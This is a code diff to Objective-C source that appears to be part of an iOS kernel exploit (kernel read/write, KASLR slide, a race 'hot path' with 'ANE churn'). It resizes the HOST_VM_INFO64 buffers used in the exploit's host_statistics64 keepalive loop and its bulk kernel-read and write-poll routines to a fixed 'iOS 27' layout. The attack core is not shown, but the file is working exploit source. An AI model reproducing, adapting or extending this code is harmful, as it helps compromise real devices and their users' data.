@@ -114,10 +114,17 @@ static const NSUInteger kMaxWriteValueLowOffsets[3] = {
     0x6aa8, 0x5cc8, 0x4ca0,
 };
 
-_Static_assert(sizeof(vm_statistics64_data_t) == 0x1a0,
-               "24B156 HOST_VM_INFO64 layout changed");
-_Static_assert(HOST_VM_INFO64_COUNT == 0x68,
-               "24B156 HOST_VM_INFO64 count changed");
+// Use the exact iOS 27 wire layout explicitly.  Older SDK headers expose a
+// shorter vm_statistics64_data_t, but the runtime still consumes and returns
+// the full 0x1a0-byte / 0x68-word HOST_VM_INFO64 record.
+enum {
+    KRWHostVMInfo64Size = 0x1a0,
+    KRWHostVMInfo64WordCount = KRWHostVMInfo64Size / sizeof(uint32_t),
+};
+_Static_assert(sizeof(vm_statistics64_data_t) <= KRWHostVMInfo64Size,
+               "SDK HOST_VM_INFO64 layout exceeds Terminus wire layout");
+_Static_assert(HOST_VM_INFO64_COUNT <= KRWHostVMInfo64WordCount,
+               "SDK HOST_VM_INFO64 count exceeds Terminus wire layout");
 _Static_assert(HOST_EXTMOD_INFO64_COUNT == 0x0c,
                "HOST_EXTMOD_INFO64 count changed");
 
@@ -373,20 +380,20 @@ static NSData *HostVMInfo64Copy(NSUInteger calls,
                                 kern_return_t *lastReturn,
                                 mach_msg_type_number_t *lastCount) {
     if (calls == 0) calls = 1;
-    vm_statistics64_data_t stats = {0};
+    uint32_t stats[KRWHostVMInfo64WordCount] = {0};
     kern_return_t kr = KERN_FAILURE;
     mach_msg_type_number_t count = 0;
     for (NSUInteger i = 0; i < calls; ++i) {
-        memset(&stats, 0, sizeof(stats));
-        count = HOST_VM_INFO64_COUNT;
+        memset(stats, 0, sizeof(stats));
+        count = KRWHostVMInfo64WordCount;
         kr = host_statistics64(mach_host_self(), HOST_VM_INFO64,
-                               (host_info64_t)&stats, &count);
-        if (kr != KERN_SUCCESS || count != HOST_VM_INFO64_COUNT) break;
+                               (host_info64_t)stats, &count);
+        if (kr != KERN_SUCCESS || count != KRWHostVMInfo64WordCount) break;
     }
     if (lastReturn) *lastReturn = kr;
     if (lastCount) *lastCount = count;
-    if (kr != KERN_SUCCESS || count != HOST_VM_INFO64_COUNT) return nil;
-    return [NSData dataWithBytes:&stats length:sizeof(stats)];
+    if (kr != KERN_SUCCESS || count != KRWHostVMInfo64WordCount) return nil;
+    return [NSData dataWithBytes:stats length:KRWHostVMInfo64Size];
 }
 
 // Allocation-free variant for the race hot path: the exploit's own ANE churn
@@ -398,7 +405,7 @@ static kern_return_t HostStatisticsFill(host_flavor_t flavor,
                                         NSUInteger calls,
                                         uint32_t *out,
                                         mach_msg_type_number_t *lastCount) {
-    if (expectedCount == 0 || expectedCount > HOST_VM_INFO64_COUNT) {
+    if (expectedCount == 0 || expectedCount > KRWHostVMInfo64WordCount) {
         return KERN_FAILURE;
     }
     if (calls == 0) calls = 1;
@@ -420,8 +427,10 @@ static NSData *HostStatisticsCacheCopy(host_flavor_t flavor,
                                        NSUInteger calls,
                                        kern_return_t *lastReturn,
                                        mach_msg_type_number_t *lastCount) {
-    if (expectedCount == 0 || expectedCount > HOST_VM_INFO64_COUNT) return nil;
-    uint32_t words[HOST_VM_INFO64_COUNT] = {0};
+    if (expectedCount == 0 || expectedCount > KRWHostVMInfo64WordCount) {
+        return nil;
+    }
+    uint32_t words[KRWHostVMInfo64WordCount] = {0};
     mach_msg_type_number_t count = 0;
     kern_return_t kr = HostStatisticsFill(flavor, expectedCount, calls, words,
                                           &count);
@@ -1871,12 +1880,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         dispatch_group_async(keepalive,
                              dispatch_get_global_queue(
                                  QOS_CLASS_USER_INITIATED, 0), ^{
-            vm_statistics64_data_t stats;
+            uint32_t stats[KRWHostVMInfo64WordCount];
             while (gKRWZeroRelayKeepalive) {
-                memset(&stats, 0, sizeof(stats));
-                mach_msg_type_number_t count = HOST_VM_INFO64_COUNT;
+                memset(stats, 0, sizeof(stats));
+                mach_msg_type_number_t count = KRWHostVMInfo64WordCount;
                 host_statistics64(mach_host_self(), HOST_VM_INFO64,
-                                  (host_info64_t)&stats, &count);
+                                  (host_info64_t)stats, &count);
                 usleep(40 * 1000);
             }
         });
@@ -3934,8 +3943,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _profile->bulkReadAckDataBase == 0 ||
         _profile->bulkReadAckFlavor == 0 ||
         _profile->bulkReadAckCount == 0 ||
-        _profile->bulkReadCount > HOST_VM_INFO64_COUNT ||
-        _profile->bulkReadAckCount > HOST_VM_INFO64_COUNT ||
+        _profile->bulkReadCount > KRWHostVMInfo64WordCount ||
+        _profile->bulkReadAckCount > KRWHostVMInfo64WordCount ||
         windowSize != 16 || ackWindowSize < sizeof(uint64_t) ||
         ackWindowSize > kKernelPageSize ||
         __builtin_add_overflow(_profile->bulkReadControlBase,
@@ -4336,7 +4345,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             return NO;
         }
 
-        uint32_t words[HOST_VM_INFO64_COUNT] = {0};
+        uint32_t words[KRWHostVMInfo64WordCount] = {0};
         mach_msg_type_number_t hostCount = 0;
         kern_return_t hostReturn = HostStatisticsFill(
             _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
@@ -4390,7 +4399,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             return [self fail:@"observed write poll limit reached"
                              code:87 error:error];
         }
-        uint32_t words[HOST_VM_INFO64_COUNT] = {0};
+        uint32_t words[KRWHostVMInfo64WordCount] = {0};
         mach_msg_type_number_t hostCount = 0;
         kern_return_t hostReturn = HostStatisticsFill(
             _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
